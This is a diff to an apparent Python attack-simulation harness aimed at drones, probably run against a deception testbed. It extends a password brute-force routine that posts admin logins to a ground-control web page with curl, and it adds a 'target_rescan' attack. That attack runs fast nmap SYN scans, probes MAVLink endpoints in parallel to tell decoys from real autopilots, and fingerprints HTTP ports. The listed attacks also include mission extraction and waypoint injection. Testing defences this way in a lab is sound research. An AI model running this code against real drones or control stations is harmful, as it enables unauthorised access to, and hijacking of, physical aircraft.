@@ -196,20 +196,22 @@ def cc_bruteforce(a, dur, rate):
     if os.environ.get("ATT_WORDLIST") == "dvd":
         words = words[:9] + ["ardupilot", "mavlink", "cyberdrone", "skydrone"] + words[9:]
     emit(a, "start")
-    t_end, n, found = time.time() + dur, 0, None
+    t_end, n, found, answered = time.time() + dur, 0, None, 0
     while time.time() < t_end and found is None:
         for w in words:
             r = subprocess.run(["curl", "-s", "-m", "3", "-o", "/dev/null", "-w", "%{http_code} %{redirect_url}",
                                 "-d", f"username=admin&password={w}", CC_WEB], capture_output=True, text=True)
             n += 1
             code, _, loc = r.stdout.partition(" ")
+            answered += code != "000"
             if code in ("301", "302", "303") and "login" not in loc:
                 found = w
                 break
             time.sleep(1.0 / rate)
             if time.time() >= t_end:
                 break
-    emit(a, "end", attempts=n, success=found is not None)
+    emit(a, "end", attempts=n, answered=answered, success=found is not None,
+         **({} if answered else {"error": "connection refused"}))
 
 
 # ----------------------------------------------------------------------------- exfiltration
@@ -400,6 +402,64 @@ def decoy_check(a, dur, rate):
     emit(a, "end", **res)
 
 
+def probe_endpoints(endpoints, timeout):
+    """decoy_check's rule on several endpoints at the same time: {"host:port": {mavlink, param_count, verdict}}"""
+    from concurrent.futures import ThreadPoolExecutor
+
+    def one(ep):
+        p = _mav_probe("tcp:" + ep, timeout)
+        if not p["heartbeat"]:
+            verdict = None
+        elif p["param_count"] is not None:
+            verdict = "decoy" if p["param_count"] < REAL_PARAM_MIN else "real"
+        else:
+            verdict = "real" if "ATTITUDE" in p["types"] else "decoy"
+        return ep, {"mavlink": p["heartbeat"], "param_count": p["param_count"], "verdict": verdict, "t_s": p["t_s"]}
+
+    with ThreadPoolExecutor(max_workers=16) as pool:
+        return dict(pool.map(one, endpoints))
+
+
+def _nmap_open(args, timeout):
+    r = subprocess.run(["nmap", "-n", "-sS", "-T5", "--min-rate", "5000", *args, "-oG", "-"], capture_output=True,
+                       text=True, timeout=timeout)
+    out = {}
+    for line in r.stdout.splitlines():
+        if "Ports:" in line:
+            out[line.split()[1]] = [int(p.split("/")[0]) for p in line.split("Ports:")[1].split(",") if "/open/" in p]
+    return {h: ps for h, ps in out.items() if ps}
+
+
+def target_rescan(a, dur, rate):
+    """Partial re-discovery of a target the attacker already knows (profile A4), cheaper than a new recon_scan.
+      ATT_RESCAN=ports    every TCP port of the known hosts (ATT_RESCAN_HOSTS): the port has moved
+      ATT_RESCAN=address  the known ports (ATT_RESCAN_PORTS) on the whole segment (ATT_RESCAN_NET): the address has
+      ATT_RESCAN=probe    no scan, only look at the endpoints in ATT_RESCAN_ENDPOINTS
+    Every open port outside ATT_CC_SIGNATURE is then checked at the same time: MAVLink or not, decoy or not, HTTP."""
+    emit(a, "start")
+    env, t0 = os.environ, time.time()
+    mode = env["ATT_RESCAN"]
+    if mode == "ports":
+        found = _nmap_open(["-p", "1-65535", *env["ATT_RESCAN_HOSTS"].split(",")], 180)
+    elif mode == "address":
+        found = _nmap_open(["-p", env["ATT_RESCAN_PORTS"], env["ATT_RESCAN_NET"]], 180)
+    else:
+        found = {}
+        for ep in env["ATT_RESCAN_ENDPOINTS"].split(","):
+            h, _, p = ep.rpartition(":")
+            found.setdefault(h, []).append(int(p))
+    t_scan = time.time() - t0
+    signature = {int(p) for p in env.get("ATT_CC_SIGNATURE", "22,554,3000").split(",")}
+    eps = [f"{h}:{p}" for h, ps in found.items() for p in ps if p not in signature]
+    probes = probe_endpoints(eps, float(env.get("ATT_PROBE_S", "6")))
+    # a scan has seen port 3000 open; a probe of a known endpoint has not
+    http = {h: [p for p in ps if (p == 3000 and mode != "probe") or (
+        (p == 3000 or (f"{h}:{p}" in probes and not probes[f"{h}:{p}"]["mavlink"])) and _http_fingerprint(h, p))]
+        for h, ps in found.items()}
+    emit(a, "end", mode=mode, open_ports=found, probes=probes, http_ports=http, t_scan_s=round(t_scan, 2),
+         t_probe_s=round(time.time() - t0 - t_scan, 2))
+
+
 def quarantine_probe(a, dur, rate):
     """Evasion of a source quarantine by a changed source address: the measurement script has given the attacker
     a fresh address (ATT_SRC); open the MAVLink TCP endpoint from it and wait for the autopilot heartbeat."""
@@ -438,6 +498,7 @@ def quarantine_probe(a, dur, rate):
 
 ATTACKS = {
     "decoy_check": (decoy_check, 1.0), "quarantine_probe": (quarantine_probe, 1.0),
+    "target_rescan": (target_rescan, 1.0),
     "recon_scan": (recon_scan, 1.0), "mavlink_fingerprint": (mavlink_fingerprint, 1.0),
     "cc_bruteforce": (cc_bruteforce, 4.0), "param_extract": (param_extract, 1.0),
     "mission_extract": (mission_extract, 1.0), "waypoint_inject": (waypoint_inject, 1.0),
